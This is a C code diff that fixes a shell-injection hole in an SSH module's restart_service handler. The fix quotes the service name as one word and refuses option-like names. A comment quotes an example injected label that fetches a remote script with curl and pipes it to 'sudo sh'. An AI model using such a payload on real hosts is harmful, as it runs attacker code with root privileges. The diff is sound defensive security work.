@@ -689,6 +689,40 @@ handle_write_file(PodSshModule *self,
 
 /* --- Handler: restart_service --- */
 
+/*
+ * ssh_restart_service_command:
+ * @service: the unit to restart, as the handler was given it
+ * @error: set when @service is refused
+ *
+ * The remote command line for restart_service. The service name is a
+ * handler parameter -- the documented example passes an alert's label
+ * straight through -- and it used to be pasted into the line the remote
+ * shell runs, so a label of `nginx; curl http://x/s | sudo sh` ran the
+ * pipeline on the host (VENTURE #856). It is one quoted word now, and a
+ * name starting with `-` is refused rather than handed to systemctl as
+ * an option.
+ *
+ * Returns: (transfer full) (nullable): the command line, or %NULL
+ */
+static gchar *
+ssh_restart_service_command(const gchar  *service,
+                            GError      **error)
+{
+    const gchar *words[] = { "sudo", "systemctl", "restart", NULL, NULL };
+
+    if (pod_shell_word_is_option(service))
+    {
+        g_set_error(error, G_IO_ERROR, G_IO_ERROR_INVALID_ARGUMENT,
+                    "ssh restart_service: refused service '%s': it would "
+                    "be read as an option", service);
+        return NULL;
+    }
+
+    words[3] = service;
+
+    return pod_shell_join_argv(words);
+}
+
 static GVariant *
 handle_restart_service(PodSshModule *self,
                        GVariant     *params,
@@ -713,18 +747,24 @@ handle_restart_service(PodSshModule *self,
         return NULL;
     }
 
+    command = ssh_restart_service_command(service, error);
+    if (command == NULL)
+        return NULL;
+
     sock = ssh_open_socket(effective_host, self->port, error);
     if (sock < 0)
+    {
+        g_free(command);
         return NULL;
+    }
 
     session = ssh_new_session(self, sock, error);
     if (session == NULL)
     {
+        g_free(command);
         close(sock);
         return NULL;
     }
-
-    command = g_strdup_printf("sudo systemctl restart %s", service);
 
     if (!ssh_exec_command(self, session, command,
                           NULL, NULL, &exit_code, error))
